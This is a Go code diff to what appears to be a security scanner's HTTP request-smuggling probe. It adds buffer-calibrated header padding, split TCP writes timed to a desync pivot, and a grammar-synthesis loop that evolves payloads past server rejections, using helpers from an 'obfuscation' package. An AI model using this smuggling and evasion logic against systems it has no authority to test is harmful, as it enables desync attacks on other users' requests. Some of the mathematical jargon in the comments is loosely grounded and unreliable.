@@ -1,6 +1,7 @@
 package probe
 
 import (
+	"bytes"
 	"context"
 	"fmt"
 	"net"
@@ -59,6 +60,32 @@ type SmuggleChainProbe struct {
 	Idle      time.Duration
 	MaxHeader int64
 	MaxBody   int64
+
+	// The following three knobs enable the physical-syntax synthesizer. They
+	// are opt-in: leaving them at zero keeps the historical byte-exact chain.
+	// EntropyOracle measures one X-Pad hypothesis. When set, ExecuteMulti
+	// calibrates B_cap with RingBufferBisector before building the payload and
+	// records the alignment target. The probe never dials on its own here: the
+	// caller owns the oracle and therefore the traffic policy.
+	EntropyOracle obfuscation.BufferOracle
+	// AlignPrefix pads the carrier header block to PrefixTargetLength(B_cap).
+	// It requires EntropyOracle and is a no-op if the page is already too long.
+	AlignPrefix bool
+
+	// SplitWrites emits the carrier payload as two pivot-aligned records with
+	// TCP_NODELAY. DesyncPivot overrides the detected boundary; zero detects
+	// it from the CL/TE framing. BufferPhaseOmega supplies the reset frequency
+	// until a Koopman fit becomes available.
+	SplitWrites      bool
+	DesyncPivot      int
+	BufferPhaseOmega float64
+
+	// GrammarVerdict enables the CEGIS loop: statuses 400/501 exclude a grammar
+	// class. MPSPairWeights couples the surviving classes ("ruleA|ruleB").
+	// GrammarSignal enables the ddmin handoff on a positive W2²/TDA/MDL signal.
+	GrammarVerdict obfuscation.GrammarOracle
+	MPSPairWeights map[string]float64
+	GrammarSignal  obfuscation.GrammarSignalOracle
 }
 
 func (p *SmuggleChainProbe) Name() string { return "smuggling/cl.te-chain" }
@@ -109,6 +136,64 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 		return nil, err
 	}
 
+	// Phase 1: calibrate the upstream page with the injected latency oracle.
+	// Wasserstein2Decompose supplies ShapeSq, the memory-buffering/streaming
+	// detector; the bisector never opens a socket itself.
+	var calibrationDetail string
+	if p.EntropyOracle != nil {
+		bisector := &obfuscation.RingBufferBisector{
+			Oracle: p.EntropyOracle,
+			Shape: func(clean, padded []float64) float64 {
+				return Wasserstein2Decompose(clean, padded).ShapeSq
+			},
+		}
+		capBytes, err := bisector.Calibrate()
+		if err != nil {
+			return nil, fmt.Errorf("probe: buffer calibration: %w", err)
+		}
+		targetLen := obfuscation.PrefixTargetLength(capBytes)
+		calibrationDetail = fmt.Sprintf("B_cap=%d prefix_target=%d", capBytes, targetLen)
+		if p.AlignPrefix {
+			payload = alignPrefixToBuffer(payload, capBytes)
+		}
+	}
+
+	// Phase 3: counterexample-guided byte chimeras. A minimized poc replaces
+	// the carrier only after a positive confirmation signal.
+	var grammarDetail string
+	if p.GrammarVerdict != nil || len(p.MPSPairWeights) > 0 {
+		synthesis, err := (&obfuscation.GrammarCEGISSynthesizer{
+			Base:        payload,
+			PairWeights: p.MPSPairWeights,
+			Verdict:     p.GrammarVerdict,
+			Signal:      p.GrammarSignal,
+		}).Synthesize()
+		if err != nil {
+			return nil, fmt.Errorf("probe: grammar synthesis: %w", err)
+		}
+		candidate := synthesis.Payload
+		if len(synthesis.Minimized) > 0 {
+			candidate = synthesis.Minimized
+		}
+		if len(candidate) > 0 {
+			payload = candidate
+		}
+		grammarDetail = fmt.Sprintf("rules=%v rejected=%v signal=%+v minimized=%t",
+			synthesis.Rules, synthesis.Rejected, synthesis.Signal, len(synthesis.Minimized) > 0)
+	}
+
+	var splitDetail string
+	if p.SplitWrites {
+		pivot := p.DesyncPivot
+		if pivot <= 0 {
+			pivot = defaultDesyncPivot(payload, variant)
+		}
+		if pivot <= 0 || pivot >= len(payload) {
+			return nil, fmt.Errorf("probe: desync pivot %d outside payload of %d bytes", pivot, len(payload))
+		}
+		splitDetail = fmt.Sprintf("pivot=%d omega=%.1frad/s", pivot, p.BufferPhaseOmega)
+	}
+
 	conn, err := source.Dial(ctx)
 	if err != nil {
 		return nil, fmt.Errorf("probe: dial for payload: %w", err)
@@ -122,6 +207,15 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 			_ = conn.Close()
 		}
 	}()
+	if calibrationDetail != "" {
+		addFindingOnce(e.res, Finding{Kind: "buffer_cap_calibrated", Confidence: ConfidenceLow, Detail: calibrationDetail})
+	}
+	if grammarDetail != "" {
+		addFindingOnce(e.res, Finding{Kind: "grammar_cegis_candidate", Confidence: ConfidenceLow, Detail: grammarDetail})
+	}
+	if splitDetail != "" {
+		addFindingOnce(e.res, Finding{Kind: "split_record_write", Confidence: ConfidenceLow, Detail: splitDetail})
+	}
 	idle := orDuration(p.Idle, 2*time.Second)
 	// Payload-response latencies are the delay-embedding samples used to lock
 	// the second chunk to the anti-phase of the backend buffer reset.
@@ -143,8 +237,24 @@ func (p *SmuggleChainProbe) ExecuteMulti(ctx context.Context, target Target, sou
 			}
 			e.attach(conn)
 		}
-		if err := e.write(payload); err != nil {
-			return e.finish(), fmt.Errorf("probe: payload write (attempt %d): %w", attempt, err)
+		var writeErr error
+		if p.SplitWrites {
+			pivot := p.DesyncPivot
+			if pivot <= 0 {
+				pivot = defaultDesyncPivot(payload, variant)
+			}
+			omega := p.BufferPhaseOmega
+			if omega == 0 && len(phaseSamples) >= 4 {
+				if fit, ok := FitBufferPhase(phaseSamples, idle); ok {
+					omega = fit.DominantOmega
+				}
+			}
+			writeErr = e.writeSplit(payload, obfuscation.NewSplitRecordWriter(pivot, omega))
+		} else {
+			writeErr = e.write(payload)
+		}
+		if writeErr != nil {
+			return e.finish(), fmt.Errorf("probe: payload write (attempt %d): %w", attempt, writeErr)
 		}
 		probeResp, readErr := e.read()
 		if readErr != nil && !isTimeout(readErr) && probeResp == nil {
@@ -429,4 +539,81 @@ func (p *SmuggleChainProbe) stubbornVictimHeaders() []rawhttp.Header {
 		out = append(out, p.VictimHeaders[action.Index])
 	}
 	return out
+}
+
+// alignPrefixToBuffer inserts an X-Pad header so that the complete header
+// block (terminator included) is exactly PrefixTargetLength(capBytes) bytes.
+// PadHeader owns the exact byte count; the CRLF before it ends the previous
+// header, so no extra CRLF is introduced.
+func alignPrefixToBuffer(payload []byte, capBytes int) []byte {
+	at := bytes.Index(payload, []byte("\r\n\r\n"))
+	if at < 0 {
+		return payload
+	}
+	padLen := obfuscation.PrefixTargetLength(capBytes) - at - len("\r\n\r\n")
+	pad, err := obfuscation.PadHeader(padLen)
+	if err != nil {
+		return payload
+	}
+	out := make([]byte, 0, len(payload)+padLen)
+	out = append(out, payload[:at]...)
+	out = append(out, '\r', '\n')
+	out = append(out, pad[:len(pad)-len("\r\n")]...)
+	out = append(out, payload[at:]...)
+	return out
+}
+
+// defaultDesyncPivot picks the byte where the two framing views diverge: after
+// the chunk-size line for TE.CL, and after the declared CL body for CL.TE.
+func defaultDesyncPivot(payload []byte, variant SmuggleVariant) int {
+	at := bytes.Index(payload, []byte("\r\n\r\n"))
+	if at < 0 {
+		return 0
+	}
+	body := payload[at+len("\r\n\r\n"):]
+	if variant == VariantTECL {
+		if end := bytes.Index(body, []byte("\r\n")); end >= 0 {
+			return at + len("\r\n\r\n") + end + len("\r\n")
+		}
+		return 0
+	}
+	if end := bytes.LastIndex(body, []byte("0\r\n\r\n")); end >= 0 {
+		return at + len("\r\n\r\n") + end + len("0\r\n\r\n")
+	}
+	return 0
+}
+
+// splitWriteRecorder delegates each split segment to the real socket while
+// keeping the probe's byte-exact audit trail: one Exchange per net.Conn.Write.
+type splitWriteRecorder struct {
+	net.Conn
+	e  *exec
+	at time.Duration
+}
+
+func (c *splitWriteRecorder) Write(p []byte) (int, error) {
+	t0 := time.Now()
+	n, err := c.Conn.Write(p)
+	took := time.Since(t0)
+	if n > 0 {
+		c.e.seq++
+		c.e.res.addWrite(c.e.seq, p[:n], c.at, took)
+		c.e.sink.record(p[:n])
+	}
+	return n, err
+}
+
+func (c *splitWriteRecorder) SetNoDelay(noDelay bool) error {
+	if conn, ok := c.Conn.(interface{ SetNoDelay(bool) error }); ok {
+		return conn.SetNoDelay(noDelay)
+	}
+	return nil
+}
+
+func (e *exec) writeSplit(payload []byte, writer *obfuscation.SplitRecordWriter) error {
+	if err := e.ctx.Err(); err != nil {
+		return err
+	}
+	_ = e.conn.SetWriteDeadline(e.deadline())
+	return writer.WriteTo(&splitWriteRecorder{Conn: e.conn, e: e, at: time.Since(e.start)}, payload)
 }
